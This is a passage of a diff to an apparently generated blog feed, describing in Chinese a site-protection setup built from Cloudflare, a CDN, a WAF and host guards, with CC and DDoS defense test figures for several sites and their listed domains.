+<p>海外采取 CF PRO 版加回原 WAF 中间节点加源站主机云锁防御</p>
+<p>国内采取融合 CDN 加回原 WAF 中间节点加源站主机安全狗防御</p>
+<p>SEC 的 CC 防御测试：95M DDOS 防御测试 (因加入了 CDN 仅测试源站):150G</p>
+<p>love 的 CC 防御测试：5M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
+<p>cheat 的 CC 防御测试：30M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
+<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3">www.yava.pw</span> 、 <span class="exturl" data-url="aHR0cDovL2Fib3V0Lndhd2FjbS5jb20=">about.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL3JhbmRvbXBhc3Mud2F3YWNtLmNvbQ==">randompass.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL2ltYWdlY29tcHJlc3Npb24ud2F3YWNtLmNvbQ==">imagecompression.wawacm.com</span>、blog.wxl.pw 无视任何攻击；</p>
+]]></content>
   </entry>
   <entry>
     <title>关闭系统更新</title>
